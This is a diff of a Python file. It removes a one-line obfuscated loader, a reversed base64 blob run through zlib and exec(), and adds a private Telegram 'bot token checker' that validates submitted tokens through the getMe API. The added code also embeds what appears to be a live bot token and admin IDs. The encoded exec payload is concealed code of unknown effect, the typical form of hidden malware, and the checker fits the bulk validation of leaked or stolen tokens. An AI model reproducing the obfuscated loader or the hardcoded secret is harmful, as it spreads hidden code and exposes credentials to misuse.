@@ -1,2 +1,325 @@
-_ = lambda __ : __import__('zlib').decompress(__import__('base64').b64decode(__[::-1]));
-exec((_)(b'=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'))
+import logging
+import asyncio
+from telegram import Update
+from telegram.ext import Application, CommandHandler, ContextTypes, MessageHandler, filters
+import requests
+import re
+from datetime import datetime
+
+# Your bot token here (get from @BotFather)
+BOT_TOKEN = "8035468304:AAH3c8ePZ50cL4AYZt17jsD3fww5Yy2WMyQ"
+
+# Admin user IDs - comma separated list of Telegram User IDs
+ADMIN_USER_IDS = "8137727084, 8076328865"  # Add multiple IDs separated by comma
+
+# Convert to list of integers
+ADMIN_IDS = [int(id.strip()) for id in ADMIN_USER_IDS.split(',') if id.strip().isdigit()]
+
+# Setup logging
+logging.basicConfig(
+    format='%(asctime)s - %(name)s - %(levelname)s - %(message)s',
+    level=logging.INFO
+)
+logger = logging.getLogger(__name__)
+
+def is_admin(user_id):
+    """Check if user is admin"""
+    return user_id in ADMIN_IDS
+
+async def notify_admins(context, unauthorized_user, message_type="attempt"):
+    """Send notification to all admins when someone tries to use bot"""
+    try:
+        if message_type == "attempt":
+            message = f"""🚨 Unauthorized Access Attempt
+
+👤 User Info:
+ID: {unauthorized_user.id}
+Username: @{unauthorized_user.username if unauthorized_user.username else 'No username'}
+Name: {unauthorized_user.first_name if unauthorized_user.first_name else 'No name'}
+
+⏰ Time: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}
+
+⚠️ This user tried to access your private bot."""
+        else:
+            message = f"""📊 Bot Checked by Admin
+
+👤 Admin Info:
+ID: {unauthorized_user.id}
+Username: @{unauthorized_user.username if unauthorized_user.username else 'No username'}
+
+🔍 Checked at: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"""
+        
+        # Send to all admins
+        for admin_id in ADMIN_IDS:
+            try:
+                await context.bot.send_message(
+                    chat_id=admin_id,
+                    text=message
+                )
+            except:
+                continue
+    except Exception as e:
+        logger.error(f"Error notifying admins: {e}")
+
+def is_valid_token(token):
+    """Check if token looks valid"""
+    # Telegram bot token pattern
+    pattern = r'^\d{8,11}:[A-Za-z0-9_-]{35}$'
+    return bool(re.match(pattern, token))
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Start command handler"""
+    user = update.effective_user
+    
+    if not is_admin(user.id):
+        await notify_admins(context, user, "attempt")
+        await update.message.reply_text(
+            f"❌ Access Denied\n\n"
+            f"This is a private bot.\n"
+            f"Your ID: {user.id}\n"
+            f"Admins have been notified."
+        )
+        return
+    
+    # Notify other admins
+    await notify_admins(context, user, "admin_activity")
+    
+    admin_list = ', '.join([str(id) for id in ADMIN_IDS])
+    welcome_msg = f"""✅ Welcome Admin {user.first_name}
+
+🤖 Private Bot Checker
+
+👑 Admins: {admin_list}
+
+📋 How to use:
+Send any bot token to check it.
+
+💡 Example token:
+1234567890:ABCdefGHIjklMNOpqrsTUVwxyz
+
+🔒 Security:
+• Multiple admins supported
+• Instant notifications
+• Private access only"""
+    
+    await update.message.reply_text(welcome_msg)
+
+async def check_bot_token(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Check bot token from any message"""
+    user = update.effective_user
+    
+    # Check if user is admin
+    if not is_admin(user.id):
+        await notify_admins(context, user, "attempt")
+        await update.message.reply_text(
+            f"❌ Private Bot\n\n"
+            f"Admins have been notified of your attempt.\n"
+            f"Your ID: {user.id}"
+        )
+        return
+    
+    # Get the message text
+    token = update.message.text.strip()
+    
+    # Check if it's a command
+    if token.startswith('/'):
+        if token == '/start':
+            await start(update, context)
+        elif token == '/help':
+            await help_command(update, context)
+        elif token == '/about':
+            await about_command(update, context)
+        elif token == '/admins':
+            await admins_command(update, context)
+        else:
+            await update.message.reply_text(
+                "❌ Unknown command.\n"
+                "Send a bot token to check it."
+            )
+        return
+    
+    # Check if it looks like a bot token
+    if not is_valid_token(token):
+        await update.message.reply_text(
+            "❌ Invalid token format.\n\n"
+            "✅ Correct format:\n"
+            "1234567890:ABCdefGHIjklMNOpqrsTUVwxyz\n\n"
+            "❌ Wrong format:\n"
+            "/search 123456...\n"
+            "Other text\n\n"
+            "💡 Get tokens from @BotFather"
+        )
+        return
+    
+    # Show typing indicator
+    await update.message.chat.send_action(action="typing")
+    
+    try:
+        # Call Telegram API
+        api_url = f"https://api.telegram.org/bot{token}/getMe"
+        response = requests.get(api_url, timeout=10)
+        data = response.json()
+        
+        if data.get('ok'):
+            bot_info = data['result']
+            
+            # Get bot information
+            username = bot_info.get('username', 'N/A')
+            bot_id = bot_info.get('id', 'N/A')
+            bot_name = bot_info.get('first_name', 'N/A')
+            
+            # Format capabilities
+            can_join = "✅ Yes" if bot_info.get('can_join_groups') else "❌ No"
+            can_read = "✅ Yes" if bot_info.get('can_read_all_group_messages') else "❌ No"
+            can_inline = "✅ Yes" if bot_info.get('supports_inline_queries') else "❌ No"
+            
+            # Create single result message - NO MARKDOWN, just plain text
+            result = f"""🤖 BOT INFORMATION FOUND
+
+📛 Username: @{username}
+🆔 Bot ID: {bot_id}
+📝 Bot Name: {bot_name}
+✅ Is Bot: Yes
+
+📊 CAPABILITIES:
+• Can Join Groups: {can_join}
+• Read All Messages: {can_read}
+• Inline Queries: {can_inline}
+
+🔑 Token Preview: {token[:10]}...
+🕒 Checked At: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"""
+            
+            # Send only ONE message with the result
+            await update.message.reply_text(result)
+            
+        else:
+            error = data.get('description', 'Unknown error')
+            await update.message.reply_text(
+                f"❌ API Error\n\n"
+                f"{error}\n\n"
+                f"Please check the token and try again."
+            )
+            
+    except requests.exceptions.ConnectionError:
+        await update.message.reply_text("❌ Connection error. Check internet.")
+    except requests.exceptions.Timeout:
+        await update.message.reply_text("⏰ Timeout. Try again.")
+    except Exception as e:
+        await update.message.reply_text(f"❌ Error: {str(e)}")
+
+async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Help command handler"""
+    user = update.effective_user
+    
+    if not is_admin(user.id):
+        await notify_admins(context, user, "attempt")
+        await update.message.reply_text("❌ Access denied")
+        return
+    
+    help_msg = """📖 HELP GUIDE
+
+HOW TO USE:
+Simply send a bot token.
+
+✅ TOKEN FORMAT:
+1234567890:ABCdefGHIjklMNOpqrsTUVwxyz
+
+📋 COMMANDS:
+/start - Start bot
+/help - This help
+/about - Bot info
+/admins - List admins
+
+💡 EXAMPLE TOKEN:
+1234567890:AAHdqTcvCH1vGWJxfSeofSAs0K5PALDsaw
+
+🔑 Get tokens from @BotFather"""
+    
+    await update.message.reply_text(help_msg)
+
+async def about_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """About command handler"""
+    user = update.effective_user
+    
+    if not is_admin(user.id):
+        await update.message.reply_text("❌ Unauthorized")
+        return
+    
+    admin_count = len(ADMIN_IDS)
+    admin_list = ', '.join([str(id) for id in ADMIN_IDS])
+    
+    about_msg = f"""🤖 PRIVATE BOT CHECKER
+
+Version: 3.0
+Admins: {admin_count} user{'s' if admin_count > 1 else ''}
+
+FEATURES:
+• Multiple admin support
+• Instant token checking
+• Admin notifications
+• Shows exact usernames
+• Single message result
+
+ADMIN IDs: {admin_list}"""
+    
+    await update.message.reply_text(about_msg)
+
+async def admins_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    """Show admin list"""
+    user = update.effective_user
+    
+    if not is_admin(user.id):
+        await update.message.reply_text("❌ Admin only command")
+        return
+    
+    admin_list = '\n'.join([f"• {admin_id}" for admin_id in ADMIN_IDS])
+    
+    admins_msg = f"""👑 ADMIN LIST
+
+{admin_list}
+
+Total: {len(ADMIN_IDS)} admin{'s' if len(ADMIN_IDS) > 1 else ''}"""
+    
+    await update.message.reply_text(admins_msg)
+
+def main():
+    """Start the bot"""
+    # Check if bot token is set
+    if BOT_TOKEN == "YOUR_BOT_TOKEN_HERE":
+        print("❌ ERROR: Set your bot token first!")
+        return
+    
+    # Create bot application
+    app = Application.builder().token(BOT_TOKEN).build()
+    
+    # Add command handlers
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(CommandHandler("help", help_command))
+    app.add_handler(CommandHandler("about", about_command))
+    app.add_handler(CommandHandler("admins", admins_command))
+    
+    # Handle ALL text messages
+    app.add_handler(MessageHandler(filters.TEXT, check_bot_token))
+    
+    # Start bot
+    print("=" * 50)
+    print("🤖 BOT CHECKER PRO")
+    print("=" * 50)
+    print(f"🔑 Bot Token: {BOT_TOKEN[:10]}...")
+    print(f"👑 Admins: {len(ADMIN_IDS)} user(s)")
+    print(f"📋 Admin IDs: {ADMIN_IDS}")
+    print("🔔 Notifications: ON")
+    print("📝 Result: Single message only")
+    print("🚀 Starting bot...")
+    print("=" * 50)
+    
+    # Run bot
+    app.run_polling(allowed_updates=Update.ALL_TYPES, drop_pending_updates=True)
+
+if __name__ == '__main__':
+    try:
+        main()
+    except KeyboardInterrupt:
+        print("\n👋 Bot stopped")
+    except Exception as e:
+        print(f"\n❌ Error: {e}")
